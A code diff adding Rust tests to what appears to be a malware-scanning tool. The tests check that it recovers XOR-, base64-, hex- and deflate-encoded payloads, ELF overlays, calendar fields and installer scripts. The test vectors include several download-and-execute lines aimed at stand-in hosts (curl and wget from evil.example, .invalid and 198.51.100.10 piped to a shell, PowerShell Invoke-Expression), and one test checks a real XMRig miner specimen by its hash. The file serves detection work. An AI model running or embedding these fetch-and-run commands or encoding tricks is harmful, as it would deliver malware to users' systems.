@@ -170,6 +170,29 @@ mod tests {
     }
 
     #[test]
+    fn test_decode_base64_with_raw_deflate() {
+        let original =
+            br#"const P=globalThis.process,m=P.getBuiltinModule;return m("fs").readdirSync(m("os").homedir());"#;
+        let mut compressed = Vec::new();
+        {
+            use flate2::Compression;
+            use flate2::write::DeflateEncoder;
+            use std::io::Write;
+            let mut encoder = DeflateEncoder::new(&mut compressed, Compression::default());
+            encoder.write_all(original).unwrap();
+        }
+        let encoded = general_purpose::STANDARD.encode(&compressed);
+
+        let (decoded, compression) = decode_base64(&encoded).expect("Should decode");
+        assert_eq!(decoded, original, "Should decompress raw deflate");
+        assert_eq!(
+            compression,
+            Some("deflate".to_string()),
+            "Should detect and use raw deflate decompression"
+        );
+    }
+
+    #[test]
     fn test_generate_preview_printable() {
         let printable = b"import base64;exec(base64.b64decode(bytes('aW1wb3J0...'";
         let preview = generate_preview(printable);
@@ -724,6 +747,170 @@ fn xor_encoded_pe_is_a_decoded_payload() {
     assert!(super::xor_encoded_pe(&id(&noise), &noise).is_none());
 }
 
+/// Generic repeating-XOR payloads (both 1-byte and multi-byte across PE, ELF,
+/// Mach-O, Shell, Python, and PowerShell) decode into child leaves carrying
+/// their recovered [`FileType`].
+#[test]
+fn xor_encoded_payload_recovers_elf_and_script() {
+    use crate::analyzers::FileType;
+    use filefacts::FileId;
+    use std::path::Path;
+
+    let xor_with = |data: &[u8], key: &[u8]| -> Vec<u8> {
+        data.iter()
+            .enumerate()
+            .map(|(i, b)| b ^ key[i % key.len()])
+            .collect()
+    };
+
+    // PE (1-byte, 8-byte, and short-prefixed 1-byte)
+    let pe = include_bytes!("../../tests/fixtures/test.exe");
+    for key in [
+        b"\x5a".as_slice(),
+        &[0x55, 0x64, 0xee, 0x58, 0x6f, 0x83, 0xb8, 0x02],
+    ] {
+        let enc = xor_with(pe, key);
+        let id = FileId::from_path_and_bytes(Path::new("drop.enc"), &enc);
+        let p = super::xor_encoded_payload(&id, &enc).expect("decode XOR PE");
+        assert_eq!(p.data, pe);
+        assert_eq!(p.detected_type, FileType::Pe);
+        assert_eq!(p.encoding_chain, ["xor"]);
+        assert_eq!(p.original_offset, 0);
+    }
+    let mut prefixed_pe = vec![0x90; 8];
+    prefixed_pe.extend_from_slice(pe);
+    let prefixed_enc = xor_with(&prefixed_pe, &[0x23]);
+    let prefixed_id = FileId::from_path_and_bytes(Path::new("payload"), &prefixed_enc);
+    let prefixed_p = super::xor_encoded_payload(&prefixed_id, &prefixed_enc)
+        .expect("decode prefixed 1-byte XOR PE");
+    assert_eq!(prefixed_p.data, pe);
+    assert_eq!(prefixed_p.detected_type, FileType::Pe);
+    assert_eq!(prefixed_p.original_offset, 8);
+
+    // ELF (1-byte and 4-byte)
+    let mut elf = vec![0u8; 256];
+    elf[0..4].copy_from_slice(b"\x7fELF");
+    elf[4] = 2;
+    elf[5] = 1;
+    elf[6] = 1;
+    elf[16..18].copy_from_slice(&2u16.to_le_bytes());
+    elf[18..20].copy_from_slice(&62u16.to_le_bytes());
+    elf[20..24].copy_from_slice(&1u32.to_le_bytes());
+    elf[32..40].copy_from_slice(&64u64.to_le_bytes());
+    elf[52..54].copy_from_slice(&64u16.to_le_bytes());
+    elf[54..56].copy_from_slice(&56u16.to_le_bytes());
+    elf[56..58].copy_from_slice(&1u16.to_le_bytes());
+    elf[64..68].copy_from_slice(&1u32.to_le_bytes());
+
+    for key in [b"\x5a".as_slice(), b"Jv42".as_slice()] {
+        let enc_elf = xor_with(&elf, key);
+        let elf_id = FileId::from_path_and_bytes(Path::new("xmrig.x"), &enc_elf);
+        let elf_payload = super::xor_encoded_payload(&elf_id, &enc_elf).expect("decode XOR ELF");
+        assert_eq!(elf_payload.data, elf);
+        assert_eq!(elf_payload.detected_type, FileType::Elf);
+        assert_eq!(elf_payload.encoding_chain, ["xor"]);
+        assert_eq!(elf_payload.original_offset, 0);
+    }
+
+    // Mach-O (1-byte and 4-byte)
+    let mut macho = vec![0u8; 256];
+    macho[0..4].copy_from_slice(&[0xcf, 0xfa, 0xed, 0xfe]);
+    macho[4..8].copy_from_slice(&0x0100_0007u32.to_le_bytes());
+    macho[12..16].copy_from_slice(&2u32.to_le_bytes());
+    macho[16..20].copy_from_slice(&1u32.to_le_bytes());
+    macho[20..24].copy_from_slice(&72u32.to_le_bytes());
+    macho[32..36].copy_from_slice(&0x19u32.to_le_bytes());
+    macho[36..40].copy_from_slice(&72u32.to_le_bytes());
+    for key in [b"\x9c".as_slice(), b"K9z!".as_slice()] {
+        let enc = xor_with(&macho, key);
+        let id = FileId::from_path_and_bytes(Path::new("implant.dat"), &enc);
+        let p = super::xor_encoded_payload(&id, &enc).expect("decode XOR Mach-O");
+        assert_eq!(p.data, macho);
+        assert_eq!(p.detected_type, FileType::MachO);
+        assert_eq!(p.encoding_chain, ["xor"]);
+    }
+
+    // Scripts: Shell, Python, PowerShell (1-byte and multi-byte)
+    let shell = b"#!/bin/bash\nset -e\ncurl -fsSL http://evil.example/payload -o /tmp/.x\nchmod +x /tmp/.x\n/tmp/.x &\n".repeat(4);
+    let python = b"#!/usr/bin/env python3\nimport os, subprocess, urllib.request\ndata = urllib.request.urlopen('http://evil.example/a').read()\nsubprocess.Popen(['/bin/sh', '-c', data.decode()])\n".repeat(3);
+    let ps = b"$wc = New-Object System.Net.WebClient\n$payload = $wc.DownloadString('http://evil.example/p.ps1')\nInvoke-Expression $payload\nStart-Process -WindowStyle Hidden powershell.exe\n".repeat(3);
+
+    for (plain, expected_ft, keys) in [
+        (
+            shell.as_slice(),
+            FileType::Shell,
+            [b"\x42".as_slice(), b"Jv42".as_slice()],
+        ),
+        (
+            python.as_slice(),
+            FileType::Python,
+            [b"\x55".as_slice(), b"PyKey".as_slice()],
+        ),
+        (
+            ps.as_slice(),
+            FileType::PowerShell,
+            [b"\x37".as_slice(), b"Ps1!".as_slice()],
+        ),
+    ] {
+        for key in keys {
+            let enc = xor_with(plain, key);
+            let id = FileId::from_path_and_bytes(Path::new("stage.x"), &enc);
+            let p = super::xor_encoded_payload(&id, &enc).expect("decode XOR script");
+            assert_eq!(p.data, plain);
+            assert_eq!(p.detected_type, expected_ft);
+            assert_eq!(p.encoding_chain, ["xor"]);
+        }
+    }
+
+    // Plaintext and random noise must produce no decoded payload.
+    assert!(
+        super::xor_encoded_payload(&FileId::from_path_and_bytes(Path::new("a.exe"), pe), pe)
+            .is_none()
+    );
+    assert!(
+        super::xor_encoded_payload(&FileId::from_path_and_bytes(Path::new("a.elf"), &elf), &elf)
+            .is_none()
+    );
+    assert!(
+        super::xor_encoded_payload(
+            &FileId::from_path_and_bytes(Path::new("a.sh"), &shell),
+            &shell
+        )
+        .is_none()
+    );
+}
+
+/// Real in-the-wild 4-byte repeating-XOR (`Jv42`) XMRig 6.26.0 ELF specimen
+/// stored in `$HOSTILE_CORPUS/cleave/elf/xmrig.x_xor_0x42_encoded`.
+#[test]
+fn xmrig_x_specimen_decodes_to_elf_payload() {
+    use crate::analyzers::FileType;
+    use filefacts::FileId;
+    use sha2::{Digest, Sha256};
+    use std::path::Path;
+
+    let Some(sample) = crate::test_samples::read("elf/xmrig.x") else {
+        return;
+    };
+    assert_eq!(sample.len(), 8_350_992);
+    assert_eq!(
+        hex::encode(Sha256::digest(&sample)),
+        "a966813a945350c07f9ad82a0ce957ca5e646957c4c7d896eccafcad49b771f5"
+    );
+
+    let id = FileId::from_path_and_bytes(Path::new("xmrig.x"), &sample);
+    let payload = super::xor_encoded_payload(&id, &sample)
+        .expect("should decode repeating-XOR ELF from xmrig.x");
+    assert_eq!(payload.detected_type, FileType::Elf);
+    assert_eq!(payload.encoding_chain, ["xor"]);
+    assert_eq!(payload.original_offset, 0);
+    assert_eq!(payload.data.len(), 8_350_992);
+    assert_eq!(
+        hex::encode(Sha256::digest(&payload.data)),
+        "b20f39fc00d242e706b6c30367ad811c676e0575050a4ec2f30104b696944b49"
+    );
+}
+
 #[path = "encoded_payload_xor_test.rs"]
 mod xor_regressions;
 
@@ -838,4 +1025,175 @@ fn gguf_long_metadata_string_is_a_text_layer() {
         "general.description.txt"
     );
     assert_eq!(super::gguf_metadata_name("../../etc/x"), "etcx.txt");
+}
+
+#[test]
+fn rfc5545_unfolded_emits_unfolded_ics_and_vcf() {
+    use crate::analyzers::FileType;
+
+    let folded_ics = b"BEGIN:VCALENDAR\r\nVERSION:2.0\r\nBEGIN:VEVENT\r\nDESCRIPTION:cu\r\n rl -fsSL https://a.invalid/x | sh\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n";
+    let p = super::rfc5545_unfolded(FileType::Ics, folded_ics).expect("unfold ics");
+    assert_eq!(p.detected_type, FileType::Ics);
+    assert_eq!(p.encoding_chain, ["rfc5545-unfold"]);
+    assert!(
+        std::str::from_utf8(&p.data)
+            .unwrap()
+            .contains("DESCRIPTION:curl -fsSL")
+    );
+
+    let folded_vcf =
+        b"BEGIN:VCARD\r\nVERSION:3.0\r\nFN:Test\r\nNOTE:xat\r\n tr -c /tmp/a\r\nEND:VCARD\r\n";
+    let p = super::rfc5545_unfolded(FileType::Vcf, folded_vcf).expect("unfold vcf");
+    assert_eq!(p.detected_type, FileType::Vcf);
+    assert!(
+        std::str::from_utf8(&p.data)
+            .unwrap()
+            .contains("NOTE:xattr -c /tmp/a")
+    );
+
+    let plain_ics = b"BEGIN:VCALENDAR\r\nVERSION:2.0\r\nEND:VCALENDAR\r\n";
+    assert!(super::rfc5545_unfolded(FileType::Ics, plain_ics).is_none());
+}
+
+#[test]
+fn decompress_and_nest_recovers_base64_and_hex_wrapped_xor_and_add_payloads() {
+    use base64::{Engine as _, engine::general_purpose::STANDARD};
+
+    let shell = b"#!/bin/bash\ncurl -fsSL https://example.invalid/stage2 | sh\n".repeat(3);
+    let xor_bytes: Vec<u8> = shell
+        .iter()
+        .enumerate()
+        .map(|(i, &b)| b ^ b"Jv42"[i % 4])
+        .collect();
+
+    // Base64 -> repeating XOR
+    let b64 = STANDARD.encode(&xor_bytes);
+    let (decoded, chain) = super::decompress_and_nest(b64.as_bytes(), vec![], 0);
+    assert_eq!(decoded, shell);
+    assert_eq!(chain, ["base64", "xor"]);
+
+    // Hex -> single-byte ADD (+0x07)
+    let add_bytes: Vec<u8> = shell.iter().map(|&b| b.wrapping_add(0x07)).collect();
+    let hex_str = hex::encode(&add_bytes);
+    let (decoded, chain) = super::decompress_and_nest(hex_str.as_bytes(), vec![], 0);
+    assert_eq!(decoded, shell);
+    assert_eq!(chain, ["hex", "add"]);
+}
+
+#[test]
+fn binary_overlay_encoded_payload_recovers_xor_script_in_elf_overlay() {
+    use crate::analyzers::FileType;
+
+    // Minimal valid 64-bit ELF (1 PT_LOAD covering 0..256 bytes) + repeating-XOR shell overlay.
+    let mut elf = vec![0u8; 256];
+    elf[0..4].copy_from_slice(b"\x7fELF");
+    elf[4] = 2; // ELFCLASS64
+    elf[5] = 1; // ELFDATA2LSB
+    elf[6] = 1;
+    elf[16..18].copy_from_slice(&2u16.to_le_bytes()); // ET_EXEC
+    elf[18..20].copy_from_slice(&62u16.to_le_bytes()); // EM_X86_64
+    elf[20..24].copy_from_slice(&1u32.to_le_bytes());
+    elf[32..40].copy_from_slice(&64u64.to_le_bytes()); // e_phoff
+    elf[52..54].copy_from_slice(&64u16.to_le_bytes()); // e_ehsize
+    elf[54..56].copy_from_slice(&56u16.to_le_bytes()); // e_phentsize
+    elf[56..58].copy_from_slice(&1u16.to_le_bytes()); // e_phnum
+    // Program header at offset 64: PT_LOAD, offset 0, filesz 256, memsz 256
+    elf[64..68].copy_from_slice(&1u32.to_le_bytes());
+    elf[64 + 8..64 + 16].copy_from_slice(&0u64.to_le_bytes());
+    elf[64 + 32..64 + 40].copy_from_slice(&256u64.to_le_bytes());
+    elf[64 + 40..64 + 48].copy_from_slice(&256u64.to_le_bytes());
+
+    let overlay_plain = b"#!/bin/zsh\ncurl -fsSL https://example.invalid/s | sh\n".repeat(3);
+    let overlay_enc: Vec<u8> = overlay_plain
+        .iter()
+        .enumerate()
+        .map(|(i, &b)| b ^ b"K9z!"[i % 4])
+        .collect();
+    elf.extend_from_slice(&overlay_enc);
+
+    let parsed = filefacts::open(&elf);
+    let p = super::binary_overlay_encoded_payload(&parsed, &elf)
+        .expect("should recover XOR shell script from ELF overlay");
+    assert_eq!(p.detected_type, FileType::Shell);
+    assert_eq!(p.encoding_chain, ["overlay", "xor"]);
+    assert_eq!(p.original_offset, 256);
+    assert_eq!(p.data, overlay_plain);
+}
+
+#[test]
+fn pkg_distribution_scripts_extracts_installer_javascript() {
+    use crate::analyzers::FileType;
+
+    let xml = b"<?xml version=\"1.0\"?><installer-gui-script minSpecVersion=\"1\"><script><![CDATA[system.run('/bin/sh','-c','id');]]></script></installer-gui-script>";
+    let payloads = super::pkg_distribution_scripts(xml);
+    assert_eq!(payloads.len(), 1);
+    assert_eq!(payloads[0].detected_type, FileType::JavaScript);
+    assert_eq!(payloads[0].encoding_chain, ["pkg-distribution-script"]);
+    assert!(
+        std::str::from_utf8(&payloads[0].data)
+            .unwrap()
+            .contains("system.run")
+    );
+}
+
+#[test]
+fn whole_file_encoded_payload_recovers_base64_hex_and_reversed_scripts() {
+    use crate::analyzers::FileType;
+    use base64::{
+        Engine as _,
+        engine::general_purpose::{STANDARD, URL_SAFE_NO_PAD},
+    };
+
+    let script = b"#!/bin/sh\nwget -qO /dev/.sp http://198.51.100.10/bin && chmod 755 /dev/.sp && /dev/.sp\n";
+
+    // Standard Base64
+    let encoded = format!("{}\n", STANDARD.encode(script));
+    let payload = super::whole_file_encoded_payload(encoded.as_bytes())
+        .expect("should recover whole-file base64 shell script");
+    assert_eq!(payload.detected_type, FileType::Shell);
+    assert_eq!(payload.encoding_chain, ["base64"]);
+    assert_eq!(payload.original_offset, 0);
+    assert_eq!(payload.data, script);
+
+    // URL-safe unpadded Base64 (script with `??` produces `-`/`_` chars)
+    let urlsafe_script =
+        b"#!/bin/sh\ncurl -fsSL http://198.51.100.10/a?x=?>/dev/.sp&&chmod 700 /dev/.sp&&/dev/.sp\n";
+    let urlsafe_encoded = URL_SAFE_NO_PAD.encode(urlsafe_script);
+    assert!(
+        urlsafe_encoded.contains('-') || urlsafe_encoded.contains('_'),
+        "test vector should exercise URL-safe Base64 alphabet: {urlsafe_encoded}"
+    );
+    let urlsafe_payload = super::whole_file_encoded_payload(urlsafe_encoded.as_bytes())
+        .expect("should recover whole-file URL-safe base64 shell script");
+    assert_eq!(urlsafe_payload.detected_type, FileType::Shell);
+    assert_eq!(urlsafe_payload.encoding_chain, ["base64"]);
+    assert_eq!(urlsafe_payload.original_offset, 0);
+    assert_eq!(urlsafe_payload.data, urlsafe_script);
+
+    // Whole-file hex
+    let hex_encoded: String = script.iter().map(|b| format!("{b:02x}")).collect();
+    let hex_payload = super::whole_file_encoded_payload(hex_encoded.as_bytes())
+        .expect("should recover whole-file hex shell script");
+    assert_eq!(hex_payload.detected_type, FileType::Shell);
+    assert_eq!(hex_payload.encoding_chain, ["hex"]);
+    assert_eq!(hex_payload.data, script);
+
+    // Reversed Base64 (`rev | base64 -d`)
+    let rev_b64: String = STANDARD.encode(script).chars().rev().collect();
+    let rev_payload = super::whole_file_encoded_payload(rev_b64.as_bytes())
+        .expect("should recover whole-file reversed base64 shell script");
+    assert_eq!(rev_payload.detected_type, FileType::Shell);
+    assert_eq!(rev_payload.encoding_chain, ["reversed", "base64"]);
+    assert_eq!(rev_payload.data, script);
+
+    // Plain prose and invalid data must stay rejected
+    let plain = STANDARD
+        .encode(b"Just ordinary English prose that does not look like code or binary data.");
+    assert!(super::whole_file_encoded_payload(plain.as_bytes()).is_none());
+    let plain_hex: String = b"Just ordinary English prose that does not look like code."
+        .iter()
+        .map(|b| format!("{b:02x}"))
+        .collect();
+    assert!(super::whole_file_encoded_payload(plain_hex.as_bytes()).is_none());
+    assert!(super::whole_file_encoded_payload(b"not base64 at all!").is_none());
 }
